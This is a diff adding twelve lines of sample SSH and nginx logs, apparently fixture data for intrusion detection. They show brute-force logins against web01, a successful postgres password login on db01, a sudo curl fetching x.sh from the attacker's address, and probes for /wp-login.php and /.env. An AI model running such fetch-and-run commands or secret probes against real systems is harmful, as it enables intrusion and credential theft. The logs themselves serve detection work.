@@ -1,0 +1,12 @@
+2026-11-24T02:11:04Z host=web01 sshd[2211]: Failed password for root from 203.0.113.45 port 51122 ssh2
+2026-11-24T02:11:06Z host=web01 sshd[2211]: Failed password for root from 203.0.113.45 port 51130 ssh2
+2026-11-24T02:11:09Z host=web01 sshd[2213]: Failed password for admin from 203.0.113.45 port 51144 ssh2
+2026-11-24T02:11:12Z host=web01 sshd[2215]: Failed password for invalid user oracle from 203.0.113.45 port 51160 ssh2
+2026-11-24T02:14:40Z host=web01 sshd[2240]: Accepted publickey for deploy from 10.0.4.12 port 40022 ssh2
+2026-11-24T03:02:17Z host=db01 sshd[981]: Failed password for postgres from 198.51.100.7 port 60111 ssh2
+2026-11-24T03:02:19Z host=db01 sshd[981]: Failed password for postgres from 198.51.100.7 port 60112 ssh2
+2026-11-24T03:05:55Z host=db01 sshd[990]: Accepted password for postgres from 198.51.100.7 port 60140 ssh2
+2026-11-24T03:06:30Z host=db01 sudo: postgres : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/curl -s http://198.51.100.7/x.sh
+2026-11-24T08:30:01Z host=web01 nginx: 192.0.2.88 "GET /wp-login.php HTTP/1.1" 404
+2026-11-24T08:30:02Z host=web01 nginx: 192.0.2.88 "GET /.env HTTP/1.1" 404
+2026-11-24T09:15:44Z host=web01 sshd[3001]: Accepted publickey for deploy from 10.0.4.12 port 40510 ssh2
